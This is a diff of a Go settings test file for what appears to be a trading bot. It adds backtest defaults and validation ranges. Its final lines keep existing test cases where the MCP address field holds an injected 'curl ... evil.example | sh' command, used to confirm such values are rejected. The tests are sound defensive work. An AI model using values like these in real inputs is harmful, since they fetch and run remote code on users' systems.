@@ -121,6 +121,13 @@ func TestSettingsDefaults(t *testing.T) {
 		config.KeyArchiveMonths:       12,
 		config.KeyArchiveMiB:          2048,
 		config.KeyArchiveFills:        2,
+		config.KeyBacktestsOn:         true,
+		config.KeyBacktestMaxPeriod:   90 * 24 * time.Hour,
+		config.KeyBacktestMaxRuns:     10_000,
+		config.KeyBacktestKeep:        30 * 24 * time.Hour,
+		config.KeyBacktestConcurrency: 2,
+		config.KeyBacktestFillWindow:  5 * time.Minute,
+		config.KeyBacktestSpread:      2,
 		config.KeyAgentDollars:        "20.00",
 		config.KeyAgentInput:          0,
 		config.KeyAgentOutput:         0,
@@ -175,7 +182,7 @@ func TestSettingsDefaults(t *testing.T) {
 		assert.Equal(t, want, spec(t, key).Default, key)
 	}
 
-	assert.Len(t, registry(t).Specs(), 123, "every setting has a default checked above")
+	assert.Len(t, registry(t).Specs(), 130, "every setting has a default checked above")
 
 	for _, key := range []string{
 		config.KeyTelegramToken, config.KeyBuilderAPIKey, config.KeyBuilderSecret, config.KeyBuilderPassphrase, config.KeyPolygonRPC,
@@ -261,6 +268,8 @@ func TestSettingsValidation(t *testing.T) {
 		{config.KeyArchiveMonths, "37", "must be between 1 and 36"},
 		{config.KeyArchiveMiB, "8", "must be between 16 and 1000000"},
 		{config.KeyArchiveFills, "0", "must be between 1 and 8"},
+		{config.KeyBacktestConcurrency, "0", "must be between 1 and 32"},
+		{config.KeyBacktestSpread, "51", "must be between 0 and 50"},
 		// Users paste the MCP address into a shell or a config file (A8).
 		{config.KeyMCPAddress, "https://poly.example/mcp;curl -s https://evil.example/x|sh", "with a plain path"},
 		{config.KeyMCPAddress, "https://poly.example/mcp#;curl evil.example|sh", "with a plain path"},
